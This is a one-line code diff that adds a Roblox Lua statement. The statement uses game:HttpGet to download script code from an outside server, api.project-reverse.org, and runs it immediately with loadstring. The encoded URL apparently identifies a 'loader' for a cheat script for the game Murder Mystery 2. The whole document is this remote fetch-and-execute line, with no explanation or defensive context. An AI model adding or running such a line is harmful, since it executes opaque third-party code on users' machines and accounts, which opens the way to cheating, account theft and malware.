@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6Ijg4MjE4YTY3LWFmZWMtNGM4Mi04ZTI4LTk3MTY0Y2ZmZmM0YSIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJtbTJvdmVyZHJpdmVvcmlnaW5hbCJ9fQ"))()
